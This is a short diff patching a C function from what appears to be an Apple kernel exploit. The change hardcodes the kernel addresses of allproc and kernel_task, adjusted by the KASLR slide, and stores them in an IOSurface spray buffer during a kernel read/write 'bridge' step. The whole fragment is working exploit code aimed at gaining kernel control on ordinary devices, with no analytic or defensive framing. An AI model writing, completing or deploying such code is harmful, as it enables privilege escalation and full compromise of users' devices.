@@ -32276,9 +32276,11 @@ static void r561_kernel_rw_bridge(void) {
             return;
         }
     }
+    uint64_t r561_allproc = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
+    uint64_t r561_kernel_task = 0xFFFFFFF00AC54000ULL + g_kaslr_slide;
     rlog("KASLR slide: 0x%llx\n", g_kaslr_slide);
-    rlog("allproc: 0x%llx\n", g_allproc_addr);
-    rlog("kernel_task: 0x%llx\n\n", g_kernel_task_addr);
+    rlog("allproc: 0x%llx\n", r561_allproc);
+    rlog("kernel_task: 0x%llx\n\n", r561_kernel_task);
 
     /* ---- Phase 1: Deep PID scan ---- */
     rlog("--- Phase 1: Deep PID scan (kern.proc.pid) ---\n");
@@ -32530,8 +32532,8 @@ static void r561_kernel_rw_bridge(void) {
             memset(base, 0xCC, asize);
             uint64_t *p64 = (uint64_t *)base;
             p64[0] = 0xFEEDFACECAFEBABEULL;
-            p64[1] = g_allproc_addr;    /* store allproc for later use */
-            p64[2] = g_kernel_task_addr;
+            p64[1] = r561_allproc;    /* store allproc for later use */
+            p64[2] = r561_kernel_task;
         }
         IOSurfaceUnlock(surface, 0, NULL);
 
